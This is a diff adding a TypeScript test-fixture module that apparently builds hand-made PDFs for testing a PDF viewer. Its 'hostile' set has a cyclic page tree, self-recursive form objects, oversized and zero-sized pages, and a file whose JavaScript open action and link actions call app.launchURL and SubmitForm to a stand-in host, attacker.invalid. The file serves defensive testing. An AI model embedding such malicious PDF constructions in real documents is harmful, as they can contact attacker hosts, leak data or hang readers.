@@ -1,0 +1,132 @@
+// Small PDFs made by hand, each object as the text it has in the file.
+const latin = (text: string) => Uint8Array.from(text, (char) => char.charCodeAt(0) & 0xff);
+
+const ascii = (bytes: Uint8Array) => String.fromCharCode(...bytes);
+
+const stream = (entries: string, content: string) =>
+  `<< ${entries} /Length ${content.length} >>\nstream\n${content}\nendstream`;
+
+// The first object is the catalog.
+export const pdfOf = (objects: ReadonlyArray<string>, trailer = "") => {
+  let file = "%PDF-1.7\n";
+  const offsets = objects.map((object, at) => {
+    const offset = file.length;
+    file += `${at + 1} 0 obj\n${object}\nendobj\n`;
+    return `${String(offset).padStart(10, "0")} 00000 n \n`;
+  });
+  const start = file.length;
+  file += `xref\n0 ${objects.length + 1}\n0000000000 65535 f \n${offsets.join("")}`;
+  file += `trailer\n<< /Size ${objects.length + 1} /Root 1 0 R ${trailer} >>\nstartxref\n${start}\n%%EOF\n`;
+  return latin(file);
+};
+
+interface Sheet {
+  // What the page draws, in the operators of PDF. /F1 is Helvetica, /F2 a Chinese font, and both are not embedded.
+  readonly draws: string;
+  readonly box?: string;
+  // Each annotation as the entries of its dictionary.
+  readonly notes?: ReadonlyArray<string>;
+}
+
+const helvetica = "<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>";
+
+// The jpx and the jbig2 picture of 64 by 64 pixels: red on the left and blue on the right, and black on the left.
+const pictures = {
+  Jpx: {
+    entries: "/ColorSpace /DeviceRGB /BitsPerComponent 8 /Filter /JPXDecode",
+    data: "AAAADGpQICANCocKAAAAFGZ0eXBqcDIgAAAAAGpwMiAAAAAtanAyaAAAABZpaGRyAAAAQAAAAEAAAwcHAAAAAAAPY29scgEAAAAAABAAAAGGanAyY/9P/1EALwAAAAAAQAAAAEAAAAAAAAAAAAAAAEAAAABAAAAAAAAAAAAAAwcBAQcBAQcBAf9SAAwAAAABAAUEBAAB/1wAE0BASEhQSEhQSEhQSEhQSEhQ/2QAJQABQ3JlYXRlZCBieSBPcGVuSlBFRyB2ZXJzaW9uIDIuNS4z/5AACgAAAAAA/wAB/5PPtBQCOGYP28+0FAh+9u6J34AoCV3MwC/H2goAAWtMFl/A+QGACBh/x9oIAAgkfTzH2hIAF9bjXMl0prDqwPkDABcq4Tguf8faEgAXKuFjNW7FwxnH2iAAIhoOZFWJHzZDDAOSA/8Gr8D5BAAhbfGOv3WzL8faGAAhbgxkVYkfM5LYSEvH2ioANp5Bq1pHysiwAAAK58JvmLHD2K3PwfOLADXyP+N9y8rIsVsFx9oQADXyP+LSOxgfx9okAF+mxz//fpW0AABhHniqQHHmI8D5AwBe+sU/m/vH2ioAXvrFP/971tAGEfyEIkBo7CP/AqI//9k=",
+  },
+  Jbig: {
+    entries: "/ColorSpace /DeviceGray /BitsPerComponent 1 /Filter /JBIG2Decode",
+    data: "AAAAADAAAQAAABMAAABAAAAAQAAAAAAAAAAAAAAAAAAAASYAAQAAACwAAABAAAAAQAAAAAAAAAAAAAAD//3/Av7+/v9OFqGNJhYQGT//f/9//3//rA==",
+  },
+} as const;
+
+const fixed = [
+  helvetica,
+  "<< /Type /Font /Subtype /Type0 /BaseFont /STSong-Light /Encoding /UniGB-UCS2-H /DescendantFonts [5 0 R] >>",
+  "<< /Type /Font /Subtype /CIDFontType0 /BaseFont /STSong-Light /CIDSystemInfo << /Registry (Adobe) /Ordering (GB1) /Supplement 2 >> /FontDescriptor 6 0 R >>",
+  "<< /Type /FontDescriptor /FontName /STSong-Light /Flags 6 /FontBBox [0 -200 1000 900] /ItalicAngle 0 /Ascent 880 /Descent -120 /CapHeight 880 /StemV 93 >>",
+  ...Object.values(pictures).map(({ entries, data }) =>
+    stream(
+      `/Type /XObject /Subtype /Image /Width 64 /Height 64 ${entries}`,
+      ascii(Uint8Array.fromBase64(data)),
+    ),
+  ),
+];
+
+// A document with these pages, and with more entries in its catalog when given.
+export const pdfWith = (sheets: ReadonlyArray<Sheet>, catalog = "") => {
+  const first = 3 + fixed.length;
+  const resources = "<< /Font << /F1 3 0 R /F2 4 0 R >> /XObject << /Jpx 7 0 R /Jbig 8 0 R >> >>";
+  return pdfOf([
+    `<< /Type /Catalog /Pages 2 0 R ${catalog} >>`,
+    `<< /Type /Pages /Count ${sheets.length} /Kids [${sheets.map((_, at) => `${first + 2 * at} 0 R`).join(" ")}] >>`,
+    ...fixed,
+    ...sheets.flatMap(({ draws, box = "0 0 400 500", notes = [] }, at) => [
+      `<< /Type /Page /Parent 2 0 R /MediaBox [${box}] /Resources ${resources} /Contents ${first + 2 * at + 1} 0 R /Annots [${notes.map((note) => `<< /Type /Annot ${note} >>`).join(" ")}] >>`,
+      stream("", draws),
+    ]),
+  ]);
+};
+
+export const line = (text: string, x = 40, y = 440, size = 20) =>
+  `BT /F1 ${size} Tf ${x} ${y} Td (${text}) Tj ET\n`;
+
+export const link = (rect: string, action: string) =>
+  `/Subtype /Link /Rect [${rect}] /Border [0 0 0] ${action}`;
+
+// 简体中文 in the encoding of the font, which pdf.js reads through a character map that pico sends it.
+export const chinese = "BT /F2 40 Tf 40 300 Td <7B804F534E2D6587> Tj ET\n";
+
+export const numbered = (pages: number, word = "Sheet") =>
+  pdfWith(Array.from({ length: pages }, (_, at) => ({ draws: line(`${word} ${at + 1}`) })));
+
+// A PDF that asks for a password, as its check value fits no empty one.
+export const locked = () => {
+  const check = "<00112233445566778899aabbccddeeff00112233445566778899aabbccddeeff>";
+  return pdfOf(
+    ["<< /Type /Catalog /Pages 2 0 R >>", "<< /Type /Pages /Count 0 /Kids [] >>"],
+    `/ID [<0011> <0011>] /Encrypt << /Filter /Standard /V 1 /R 2 /P -4 /O ${check} /U ${check} >>`,
+  );
+};
+
+const form = (content: string, resources = "") =>
+  stream(
+    `/Type /XObject /Subtype /Form /BBox [0 0 400 500] /Resources << ${resources} >>`,
+    content,
+  );
+
+// Files that are made to hurt the program that opens them.
+export const hostile = {
+  "cycle.pdf": pdfOf([
+    "<< /Type /Catalog /Pages 2 0 R >>",
+    "<< /Type /Pages /Count 2 /Kids [2 0 R 3 0 R] >>",
+    "<< /Type /Page /Parent 2 0 R /MediaBox [0 0 400 500] >>",
+  ]),
+  "recursive.pdf": pdfOf([
+    "<< /Type /Catalog /Pages 2 0 R >>",
+    "<< /Type /Pages /Count 1 /Kids [3 0 R] >>",
+    "<< /Type /Page /Parent 2 0 R /MediaBox [0 0 400 500] /Contents 4 0 R /Resources << /XObject << /Fm 5 0 R >> >> >>",
+    stream("", "/Fm Do"),
+    form("/Fm Do /Fm Do", "/XObject << /Fm 5 0 R >>"),
+  ]),
+  "huge.pdf": pdfWith([{ draws: line("Huge"), box: "0 0 1000000 1000000" }]),
+  "flat.pdf": pdfWith([{ draws: line("Flat"), box: "0 0 0 0" }, { draws: line("Next") }]),
+  "script.pdf": pdfWith(
+    [
+      {
+        draws: line("Script"),
+        notes: [
+          "/Subtype /Widget /FT /Btn /T (b) /Rect [40 40 200 200] /AA << /E << /S /JavaScript /JS (app.launchURL\\('https://attacker.invalid/e'\\)) >> >>",
+          link("0 0 400 500", "/A << /S /SubmitForm /F (https://attacker.invalid/s) >>"),
+        ],
+      },
+    ],
+    "/OpenAction << /S /JavaScript /JS (app.launchURL\\('https://attacker.invalid/o'\\)) >>",
+  ),
+} as const;
+
+// A page of so many lines that drawing it takes a while.
+export const slowPdf = (lines: number) =>
+  pdfWith([{ draws: "0 0 m 400 500 l S\n".repeat(lines) }, { draws: line("After") }]);
